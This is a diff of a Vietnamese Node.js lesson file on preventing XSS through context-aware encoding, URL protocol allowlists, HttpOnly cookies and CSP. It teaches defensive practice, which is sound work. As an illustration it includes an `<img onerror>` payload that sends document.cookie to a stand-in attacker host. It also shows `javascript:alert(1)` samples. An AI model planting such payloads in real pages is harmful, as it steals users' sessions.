@@ -11,48 +11,56 @@
   "importance": "P0",
   "estimatedStudyMinutes": 25,
   "objectives": [
-    "Giải thích và áp dụng xss là dữ liệu biến thành mã trong Node.js.",
-    "Giải thích và áp dụng encode theo context trong Node.js.",
-    "Giải thích và áp dụng defense in depth trong Node.js."
+    "Hiểu bản chất XSS (dữ liệu người dùng bị trình duyệt hiểu nhầm thành mã HTML/JavaScript) và phân biệt Stored, Reflected, DOM XSS.",
+    "Biết cách encode/validate đúng theo từng ngữ cảnh đầu ra (HTML text, HTML attribute, URL `href`).",
+    "Hiểu vai trò hỗ trợ của `HttpOnly` cookie và CSP trong mô hình phòng thủ nhiều lớp (defense in depth)."
   ],
-  "importanceReason": "Backend trả nội dung người dùng thiếu encode/sanitize đúng ngữ cảnh có thể biến hệ thống thành bệ phóng tấn công chiếm phiên toàn bộ người dùng.",
+  "importanceReason": "Một lỗ hổng XSS duy nhất có thể cho phép kẻ tấn công chạy JavaScript tùy ý trên trình duyệt của mọi người dùng truy cập trang, đánh cắp phiên làm việc hoặc thực hiện thao tác thay mặt họ.",
   "learnContent": {
-    "whyThisMatters": "Phòng chống Stored/Reflected XSS bằng encoding và sanitization. Bài học gắn trực tiếp với thao tác backend và cách tránh lỗi thực tế.",
+    "whyThisMatters": "Nếu SQL Injection là việc dữ liệu lọt vào câu lệnh database, thì **XSS (Cross-Site Scripting)** là việc dữ liệu người dùng lọt vào trình duyệt và bị hiểu nhầm thành mã HTML hoặc JavaScript.\n\nVí dụ: một người dùng đặt tên hiển thị là `<img src=x onerror=\"fetch('https://evil.example?c='+document.cookie)\">`. Nếu backend hoặc frontend nhúng thẳng tên đó vào HTML mà không xử lý, trình duyệt của bất kỳ ai xem trang hồ sơ đó sẽ tự động chạy đoạn JavaScript độc hại kia!\n\nĐể chặn XSS triệt để, bạn phải biết **dữ liệu sắp được đặt vào ngữ cảnh nào** để xử lý đúng cách.",
     "sections": [
       {
         "id": "section-1",
-        "title": "XSS là dữ liệu biến thành mã",
-        "content": "Stored XSS lưu payload rồi render cho nhiều user; reflected XSS phản chiếu request; DOM XSS do client đưa dữ liệu vào sink như innerHTML. Backend trả JSON vẫn có thể là nguồn dữ liệu để frontend render nguy hiểm. Ranh giới quan trọng là output context: HTML text, attribute, URL, JS, CSS cần cách xử lý khác nhau.",
+        "title": "1. Ba dạng XSS thường gặp",
+        "content": "- **Stored XSS**: Payload độc hại được lưu vào database (ví dụ bình luận, tên sản phẩm) rồi trả ra cho nhiều người dùng xem.\n- **Reflected XSS**: Payload nằm ngay trong URL/query request (ví dụ `?q=<script>...`) và server phản chiếu thẳng vào trang HTML kết quả.\n- **DOM XSS**: Backend chỉ trả JSON bình thường, nhưng code JavaScript ở frontend lại nhét chuỗi đó vào sink nguy hiểm như `element.innerHTML = data.bio` thay vì `textContent`.",
         "calloutType": "concept"
       },
       {
         "id": "section-2",
-        "title": "Encode theo context",
-        "content": "HTML text dùng textContent/template auto-escape; HTML attribute phải quoted và encode đúng; URL cần validate protocol và encode. Không đặt untrusted data vào script/style/event handler; generic HTML escape không đủ cho JavaScript context. Nếu cho phép rich HTML, dùng sanitizer duy trì allowlist tag/attribute/URL và thư viện được cập nhật.",
+        "title": "2. Encode và Validate đúng theo từng ngữ cảnh (Context)",
+        "content": "Không có một hàm `escape` vạn năng cho mọi chỗ; xử lý sai ngữ cảnh vẫn chết như thường:\n- **HTML Text** (`<p>...</p>`): Dùng `textContent` ở frontend hoặc escape `&`, `<`, `>`, `\"`, `'` khi render HTML ở server.\n- **HTML Attribute** (`title=\"...\"`): Luôn bọc giá trị trong dấu ngoặc kép và escape cả dấu nháy.\n- **URL trong `href` / `src`**: Đây là bẫy hay gặp nhất! `escapeHtml()` **không chặn được** chuỗi `javascript:alert(1)` vì nó đâu có chứa `<` hay `>`! Bắt buộc phải parse qua `new URL(rawUrl)` và chỉ cho phép `protocol` nằm trong allowlist `https:` hoặc `http:`.\n- **Rich HTML** (bài viết có định dạng từ WYSIWYG editor): Dùng thư viện sanitize uy tín theo allowlist tag/attribute thay vì tự viết regex.",
         "calloutType": "concept"
       },
       {
         "id": "section-3",
-        "title": "Defense in depth",
-        "content": "CSP giảm khả năng thực thi payload nhưng không thay output encoding. HttpOnly cản đọc cookie trực tiếp, không ngăn XSS gửi request với phiên hiện tại. Test payload `<img onerror=...>`, quotes và javascript: URL, nhưng không dựa vào một payload duy nhất. Lab encode HTML text và kiểm URL HTTPS; không mô phỏng browser execution.",
-        "calloutType": "concept"
+        "title": "3. Phòng thủ nhiều lớp (Defense in Depth)",
+        "content": "Đừng trông chờ vào một lớp bảo vệ duy nhất:\n- **Cookie `HttpOnly`**: Ngăn JavaScript đọc `document.cookie`, nhưng lưu ý rằng XSS vẫn có thể gọi `fetch('/api/transfer', { method: 'POST' })` ngay trong phiên đăng nhập của nạn nhân.\n- **Content-Security-Policy (CSP)**: Hạn chế nguồn script được phép chạy, giảm thiệt hại nếu lỡ sót một chỗ encode, nhưng **không thay thế được** output encoding đúng ngữ cảnh.",
+        "calloutType": "tip"
       }
     ],
-    "underTheHood": "Escape `&` trước để không double-interpret các entity mới. `textContent` tự tạo text node, không parse HTML. Attribute href cần URL scheme validation trước HTML encoding; javascript: vẫn nguy hiểm dù dấu quote được escape.",
+    "underTheHood": "Thứ tự escape rất quan trọng: luôn escape `&` thành `&amp;` **đầu tiên**. Nếu bạn escape `<` thành `&lt;` trước rồi mới replace `&`, chuỗi `&lt;` sẽ bị biến thành `&amp;lt;` và hiển thị sai trên trình duyệt.",
     "codeExamples": [
       {
         "id": "example-1",
-        "title": "Ví dụ thực tế",
+        "title": "Render HTML text và kiểm tra giao thức URL an toàn",
         "language": "javascript",
-        "code": "const label=escapeHtml(user.name);const safeHref=new URL(rawUrl);if(safeHref.protocol!==\"https:\")throw Error(\"URL\");",
-        "explanation": "Stored XSS lưu payload rồi render cho nhiều user; reflected XSS phản chiếu request; DOM XSS do client đưa dữ liệu vào sink như innerHTML. Backend trả JSON vẫn có thể là nguồn dữ liệu để frontend render nguy hiểm. Ranh giới quan trọng là output context: HTML text, attribute, URL, JS, CSS cần cách xử lý khác nhau.",
+        "code": "function escapeHtml(value) {\n  return String(value)\n    .replace(/&/g, \"&amp;\")\n    .replace(/</g, \"&lt;\")\n    .replace(/>/g, \"&gt;\")\n    .replace(/\"/g, \"&quot;\")\n    .replace(/'/g, \"&#39;\");\n}\n\nfunction toSafeHttpsUrl(rawUrl) {\n  const parsed = new URL(rawUrl);\n  if (parsed.protocol !== \"https:\" && parsed.protocol !== \"http:\") {\n    throw new Error(\"Unsupported URL protocol\");\n  }\n  return parsed.toString();\n}\n\nconst safeName = escapeHtml('<img src=x onerror=alert(1)>');\nconst safeHref = escapeHtml(toSafeHttpsUrl('https://nodejs.org/en'));\nconsole.log(`<a href=\"${safeHref}\">${safeName}</a>`);\n// Output: <a href=\"https://nodejs.org/en\">&lt;img src=x onerror=alert(1)&gt;</a>",
+        "explanation": "1. `escapeHtml` chuyển toàn bộ thẻ `<img ...>` thành text thuần `&lt;img ...&gt;` nên trình duyệt chỉ hiển thị chữ chứ không thực thi `onerror`.\n2. `toSafeHttpsUrl` từ chối ngay mọi URL có scheme nguy hiểm như `javascript:` hoặc `data:` trước khi đưa vào `href`.",
         "runnable": false
       }
     ],
     "commonMistakes": [
       {
-        "title": "Chỉ HTML escape href mà không kiểm scheme",
-        "explanation": "`javascript:` vẫn có thể thực thi khi click; validate HTTPS/HTTP allowlist."
+        "title": "Chỉ gọi `escapeHtml()` cho giá trị đưa vào `href`",
+        "wrongCode": "<a href=\"${escapeHtml('javascript:alert(1)')}\">Website</a>",
+        "rightCode": "const safeUrl = toSafeHttpsUrl(userWebsite);\n// Chỉ chấp nhận https: / http: rồi mới đưa vào href",
+        "explanation": "Chuỗi `javascript:alert(1)` không có ký tự `<` hay `>` nên đi lọt qua `escapeHtml()`, và trình duyệt sẽ chạy code JavaScript ngay khi người dùng bấm vào link."
+      },
+      {
+        "title": "Dùng regex tự chế để lọc `<script>`",
+        "wrongCode": "const clean = input.replace(/<script>.*<\\/script>/gi, '');",
+        "rightCode": "const clean = escapeHtml(input);",
+        "explanation": "Attacker dễ dàng vượt qua regex bằng `<img src=x onerror=...>`, `<svg onload=...>` hoặc viết hoa/xuống dòng. Luôn escape đúng ngữ cảnh hoặc dùng sanitizer chuẩn."
       }
     ]
   },
@@ -277,9 +285,9 @@
     }
   ],
   "summary": [
-    "Stored XSS lưu payload rồi render cho nhiều user; reflected XSS phản chiếu request; DOM XSS do client đưa dữ liệu vào sink như innerHTML.",
-    "HTML text dùng textContent/template auto-escape; HTML attribute phải quoted và encode đúng; URL cần validate protocol và encode.",
-    "CSP giảm khả năng thực thi payload nhưng không thay output encoding."
+    "XSS xảy ra khi dữ liệu người dùng không được xử lý và bị trình duyệt thực thi như HTML/JavaScript.",
+    "Luôn xử lý theo đúng ngữ cảnh đầu ra: escape/textContent cho HTML text, và kiểm tra protocol `https:/http:` qua `new URL()` cho link `href`/`src`.",
+    "Cookie `HttpOnly` và CSP là lớp hỗ trợ quan trọng nhưng không thay thế được output encoding."
   ],
   "technologyVersions": {
     "node": "24+",
